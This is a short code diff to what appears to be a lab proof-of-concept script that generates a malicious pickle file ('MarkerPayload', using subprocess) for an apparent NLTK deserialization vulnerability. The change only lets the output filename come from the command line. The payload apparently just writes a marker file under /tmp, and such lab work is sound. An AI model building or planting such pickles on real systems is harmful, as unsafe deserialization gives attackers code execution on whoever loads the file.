@@ -6,6 +6,7 @@ It is intended for the local broken-branch Docker lab only.
 import os
 import pickle
 import subprocess
+import sys
 
 MARKER_PATH = "/tmp/nltk-cve-78683-lab-proof.txt"
 
@@ -19,7 +20,7 @@ class MarkerPayload:
         )
 
 
-output = "lab-model.pkl"
+output = sys.argv[1] if len(sys.argv) > 1 else "lab-model.pkl"
 with open(output, "wb") as payload_file:
     payload_file.write(pickle.dumps(MarkerPayload()))
 print(f"Created {os.path.abspath(output)} ({os.path.getsize(output)} bytes)")
